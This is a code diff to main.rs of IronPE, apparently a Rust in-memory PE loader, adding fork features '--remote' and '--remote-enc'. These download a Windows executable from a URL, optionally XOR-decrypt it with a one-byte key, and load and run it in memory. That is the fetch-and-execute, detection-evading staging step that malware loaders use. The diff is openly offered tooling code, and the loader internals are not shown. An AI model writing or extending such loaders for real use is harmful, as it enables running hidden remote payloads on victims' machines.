@@ -1,15 +1,19 @@
 //main.rs
 //Author: iss4cf0ng/ISSAC
 //GitHub: https://github.com/iss4cf0ng/IronPE
+//
+//Fork additions (--remote fetching): Knowntonone
 
 #![allow(non_snake_case)]
 
 mod loader;
 mod logger;
 mod pe_structures;
+mod remote;
 
 use loader::{X64PeLoader, X86PeLoader};
 use logger::{log_error, log_info, log_ok};
+use remote::{detect_architecture, download_and_decrypt, download_file};
 use std::env;
 use std::fs;
 
@@ -32,6 +36,7 @@ const DESCRIPTION: &str = "Author: iss4cf0ng/ISSAC\nGitHub: https://github.com/i
 const USAGE: &str = "Example:
 \tIronPE.exe --x86 <FilePath>
 \tIronPE.exe --x64 <FilePath>
+\tIronPE.exe --remote <URL>
 \tIronPE.exe --coffee
 ";
 
@@ -93,6 +98,89 @@ fn run(args: &[String]) -> Result<(), String> {
         "--coffee" => {
             println!("{}", COFFEE);
             Ok(())
+        }
+
+        "--remote" => {
+            log_info("Action => remote loading...");
+
+            let bytes = download_file(&args[2])?;
+            log_ok(&format!("Fetched {} bytes", bytes.len()));
+
+            match detect_architecture(&bytes)?.as_str() {
+                "x64" => {
+                    log_info("Detected x64 PE");
+
+                    if cfg!(target_pointer_width = "32") {
+                        return Err(
+                            "Current process is x86, cannot load an x64 PE from a 32-bit process."
+                                .to_string(),
+                        );
+                    }
+
+                    let pe = X64PeLoader::new(bytes)?;
+                    if pe.is_32bit_header() {
+                        return Err("This is not an x64 PE file.".to_string());
+                    }
+
+                    log_ok(&format!("Image base = {:#X}", pe.optional_header64.image_base));
+                    load_x64(&pe)
+                }
+                "x86" => {
+                    log_info("Detected x86 PE");
+
+                    if cfg!(target_pointer_width = "64") {
+                        return Err(
+                            "Current process is x64, cannot load an x86 PE from a 64-bit process."
+                                .to_string(),
+                        );
+                    }
+
+                    let pe = X86PeLoader::new(bytes)?;
+                    if !pe.is_32bit() {
+                        return Err("This is not an x86 (PE32) file.".to_string());
+                    }
+
+                    log_ok(&format!("Image base = {:#X}", pe.optional_header.image_base));
+                    load_x86(&pe)
+                }
+                other => Err(format!("Unsupported architecture: {}", other)),
+            }
+        }
+
+        "--remote-enc" => {
+            if args.len() < 4 {
+                return Err("Usage: IronPE.exe --remote-enc <url> <key_hex>".to_string());
+            }
+            log_info("Action => remote loading (XOR encrypted payload)...");
+
+            let key = u8::from_str_radix(args[3].trim_start_matches("0x"), 16)
+                .map_err(|e| format!("Invalid key: {}", e))?;
+            let bytes = download_and_decrypt(&args[2], key)?;
+            log_ok(&format!("Decrypted {} bytes", bytes.len()));
+
+            match detect_architecture(&bytes)?.as_str() {
+                "x64" => {
+                    if cfg!(target_pointer_width = "32") {
+                        return Err(
+                            "Current process is x86, cannot load an x64 PE from a 32-bit process."
+                                .to_string(),
+                        );
+                    }
+                    let pe = X64PeLoader::new(bytes)?;
+                    load_x64(&pe)
+                }
+                "x86" => {
+                    if cfg!(target_pointer_width = "64") {
+                        return Err(
+                            "Current process is x64, cannot load an x86 PE from a 64-bit process."
+                                .to_string(),
+                        );
+                    }
+                    let pe = X86PeLoader::new(bytes)?;
+                    load_x86(&pe)
+                }
+                other => Err(format!("Unsupported architecture: {}", other)),
+            }
         }
 
         "--x86" => {
